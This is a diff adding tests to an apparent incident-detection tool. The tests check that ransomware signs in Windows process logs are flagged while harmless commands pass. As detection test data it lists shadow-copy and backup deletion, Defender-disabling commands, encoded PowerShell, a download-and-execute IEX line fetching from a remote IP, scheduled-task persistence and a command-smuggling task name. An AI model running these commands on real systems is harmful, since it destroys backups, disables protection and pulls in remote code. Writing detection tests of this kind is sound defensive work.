@@ -871,3 +871,42 @@ test('finding verdict filters preserve findings and navigate only visible result
   verdicts.d = 'confirmed';
   assert.equal(stepFinding(findings, verdicts, 'pending', 'a', 1), null);
 });
+
+import { decodePowerShell } from '../js/rules.js';
+const proc = (cmd, user = 'pat', min = 0) => `2026-12-21T12:${String(min).padStart(2, '0')}:00+00:00 PC-1 EventID=4688 SubjectUserName=${user} CommandLine="${cmd}"`;
+const utf16 = s => Buffer.from(s, 'utf16le').toString('base64');
+test('ransomware signs: deleted backups, weakened antivirus, hidden PowerShell and scheduled tasks', () => {
+  const hits = cmd => analyze(proc(cmd)).findings.map(f => f.rule.id).filter(id => ['recovery-off', 'defender-off', 'hidden-powershell', 'new-task'].includes(id));
+  for (const [id, bad, harmless] of [
+    ['recovery-off', ['vssadmin delete shadows /all', 'C:\\Windows\\System32\\vssadmin.exe Delete Shadows /for=C:', 'wmic shadowcopy delete', 'wbadmin delete catalog -quiet', 'bcdedit /set {default} recoveryenabled No', "powershell Get-WmiObject Win32_ShadowCopy | Remove-WmiObject"],
+      ['vssadmin list shadows', 'wbadmin start backup -backupTarget:E:', 'bcdedit /enum', 'bcdedit /set {default} recoveryenabled yes', 'wmic shadowcopy list']],
+    ['defender-off', ['powershell Set-MpPreference -DisableRealtimeMonitoring $true', 'powershell Add-MpPreference -ExclusionPath C:\\x', 'sc stop WinDefend', 'sc config WinDefend start= disabled'],
+      ['powershell Get-MpPreference', 'powershell Set-MpPreference -DisableRealtimeMonitoring $false', 'sc query WinDefend', 'sc stop Spooler']],
+    ['hidden-powershell', [`powershell -enc ${utf16('Get-Date; whoami')}`, `pwsh.exe -NoP -EncodedCommand ${utf16('Get-Process | Out-Null')}`, "powershell IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a')"],
+      ['powershell -File C:\\scripts\\backup.ps1', 'powershell -ExecutionPolicy Bypass -File install-everything.ps1', 'powershell Invoke-WebRequest https://example.com/file.zip -OutFile f.zip']],
+    ['new-task', ['schtasks /create /tn Update /tr C:\\a.exe /sc daily', 'powershell Register-ScheduledTask -TaskName Update'], ['schtasks /query', 'schtasks /run /tn Backup', 'powershell Get-ScheduledTask']]
+  ]) {
+    for (const c of bad) assert.deepEqual(hits(c), [id], c);
+    for (const c of harmless) assert.deepEqual(hits(c), [], c);
+  }
+  // What a hidden command does is checked too, and odd input is left alone.
+  assert.deepEqual(hits(`powershell -e ${utf16('vssadmin delete shadows /all')}`).sort(), ['hidden-powershell', 'recovery-off']);
+  assert.equal(decodePowerShell(`powershell -ec ${utf16('whoami /all')}`), 'whoami /all');
+  for (const odd of ['', undefined, 'powershell -enc AAAA', `powershell -enc ${Buffer.from('plain ascii, not utf-16').toString('base64')}`, 'powershell -enc ' + 'A'.repeat(64)]) assert.equal(decodePowerShell(odd), null);
+  // Event Viewer's XML works as well.
+  const xml = prepare(winEvent(4688, 5, { SubjectUserName: 'pat', TargetUserName: '-', CommandLine: 'vssadmin.exe delete shadows /all' }));
+  assert.equal(analyze(xml.text).findings[0].id, 'recovery-off:pat');
+});
+test('ransomware case: one storyline, the first step is to disconnect, and task names stay safe', () => {
+  const c = caseOf('ransomware'), a = shortAnswer(c), s = c.storylines[0];
+  assert.equal(c.storylines.length, 1); assert.equal(s.src, '203.0.113.170');
+  assert.ok(!c.findings.some(f => f.key === 'it.admin'), 'listing restore copies is harmless');
+  assert.match(narrate(s).map(p => p.text).join('\n'), /Decoded, it says: `IEX .*198\.51\.100\.77\/update\.ps1/);
+  assert.match(a.next[0], /^Disconnect FRONTDESK-PC from the network/);
+  assert.ok(responsePlan(s).some(p => p.commands.some(x => x.text === 'Unregister-ScheduledTask -TaskName OneDriveSync')));
+  assert.deepEqual(commandsFor('task', 'a;reboot', [{ parser: 'windows', fields: {} }]), []);
+  // Without a login to tie it to, deleted backups still come first.
+  const alone = analyze(proc('vssadmin delete shadows /all')), b = shortAnswer({ ...alone });
+  assert.equal(b.level, 'high'); assert.match(b.title, /could be ransomware/); assert.match(b.next[0], /disconnect PC-1/);
+  assert.notEqual(shortAnswer({ ...alone, verdicts: { 'recovery-off:pat': 'benign' } }).level, 'high');
+});
